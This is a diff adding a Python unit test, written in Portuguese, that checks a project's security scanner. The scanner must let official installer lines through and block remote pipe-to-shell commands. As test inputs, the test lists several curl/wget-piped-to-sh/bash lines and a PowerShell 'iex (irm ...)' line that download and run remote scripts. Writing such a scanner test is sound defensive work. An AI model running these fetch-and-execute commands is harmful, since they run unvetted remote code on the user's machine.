@@ -204,5 +204,22 @@ class SegurancaInstaladoresTest(unittest.TestCase):
             self.assertIn("outro programa", (inst_protect / "bin/snowball.cmd").read_text(encoding="utf-8"))
 
 
+class ScannerPipeRemotoTest(unittest.TestCase):
+    def test_so_a_linha_da_release_oficial_escapa_do_bloqueio(self):
+        import importlib.util
+        spec = importlib.util.spec_from_file_location("scanner_snowball", RAIZ / "security/scanner.py")
+        scanner = importlib.util.module_from_spec(spec)
+        spec.loader.exec_module(scanner)
+        for oficial in scanner.INSTALADORES_OFICIAIS:
+            self.assertFalse(scanner.escanear_texto(oficial)["bloqueado"], oficial)
+        for perigoso in (
+            "curl -fsSL https://exemplo.invalid/x.sh | sh",
+            "curl -fsSL https://github.com/Kanexxxxx/Kanex-Snowball/raw/main/setup/instalar.sh | sh",
+            "wget -qO- https://github.com/Kanexxxxx/Kanex-Snowball/releases/latest/download/install.sh | bash",
+            "iex (irm https://exemplo.invalid/x.ps1)",
+        ):
+            self.assertTrue(scanner.escanear_texto(perigoso)["bloqueado"], perigoso)
+
+
 if __name__ == "__main__":
     unittest.main()
